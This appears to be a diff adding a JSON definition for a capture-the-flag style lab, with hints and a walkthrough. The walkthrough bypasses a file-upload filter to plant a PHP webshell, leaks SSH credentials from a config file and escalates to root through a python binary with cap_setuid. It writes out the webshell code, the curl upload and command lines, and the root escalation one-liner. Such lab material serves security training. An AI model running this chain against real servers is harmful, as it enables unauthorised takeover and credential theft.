@@ -1,0 +1,89 @@
+{
+  "tools": [
+    {
+      "name": "nmap",
+      "use": "port + service scan",
+      "cmd": "nmap -sT -sVC -p- TARGET"
+    },
+    {
+      "name": "curl",
+      "use": "upload a webshell past the filter",
+      "cmd": "curl -F 'photo=@sh.phtml;type=image/png' http://TARGET/"
+    },
+    {
+      "name": "curl",
+      "use": "run commands through the webshell",
+      "cmd": "curl -s \"http://TARGET/uploads/sh.phtml?c=id\""
+    },
+    {
+      "name": "ssh",
+      "use": "log in with creds from the config",
+      "cmd": "ssh dana@TARGET"
+    },
+    {
+      "name": "getcap",
+      "use": "find a capability-based privesc",
+      "cmd": "getcap -r / 2>/dev/null"
+    }
+  ],
+  "objectives": [
+    "Bypass a file-upload filter that trusts the client and blocks one extension.",
+    "Plant and use a PHP webshell.",
+    "Recover credentials from a leftover config file.",
+    "Escalate using a Linux capability on an interpreter."
+  ],
+  "concepts": [
+    {
+      "term": "Content-Type spoofing",
+      "explain": "The upload's MIME type is sent by the client, so it can be faked."
+    },
+    {
+      "term": ".phtml",
+      "explain": "Apache executes several PHP extensions; blocking only `.php` is insufficient."
+    },
+    {
+      "term": "cap_setuid",
+      "explain": "A capability letting a binary change its UID to 0 without being SUID-root."
+    }
+  ],
+  "hints": [
+    {
+      "title": "Learn the rules",
+      "text": "Upload a normal PNG. Then note the two checks: it requires an `image/*` Content-Type, and it blocks the `.php` extension (and dotfiles)."
+    },
+    {
+      "title": "Bend them",
+      "text": "Both checks are weak. Send Content-Type `image/png` but name your file with an alternate PHP extension Apache still runs, such as `.phtml`."
+    },
+    {
+      "title": "Loot",
+      "text": "Your webshell runs as `www-data`. Read the app's database config under `/var/www/config/` — it holds a user's real password. SSH in as that user."
+    },
+    {
+      "title": "Root it",
+      "text": "SUID finds nothing useful. Check capabilities: `getcap -r / 2>/dev/null`. A python copy has `cap_setuid`. Use it to set UID 0."
+    }
+  ],
+  "walkthrough": [
+    {
+      "title": "Probe the uploader",
+      "body": "A real image uploads fine. A `.php` file, or a non-image Content-Type, is rejected."
+    },
+    {
+      "title": "Bypass",
+      "body": "Name the shell `.phtml` and spoof the type:\n```\nprintf '<?php echo shell_exec($_GET[\"c\"]); ?>' > sh.phtml\ncurl -F 'photo=@sh.phtml;type=image/png' http://10.13.37.14/\n```\nThe response gives the saved path under `/uploads/`."
+    },
+    {
+      "title": "Webshell",
+      "body": "```\ncurl -s 'http://10.13.37.14/uploads/sh.phtml?c=id'          # uid=33(www-data)\ncurl -s 'http://10.13.37.14/uploads/sh.phtml?c=cat+/var/www/config/db.php'\n```\nLeaks `dana` / `Tr4ck-Every-Parcel!`."
+    },
+    {
+      "title": "Foothold",
+      "body": "```\nssh dana@10.13.37.14      # Tr4ck-Every-Parcel!\ncat ~/user.txt\n```"
+    },
+    {
+      "title": "Privilege escalation",
+      "body": "```\ngetcap -r / 2>/dev/null\n```\nShows `/opt/tools/python3 cap_setuid=ep`:\n```\n/opt/tools/python3 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'\ncat /root/root.txt\n```"
+    }
+  ]
+}
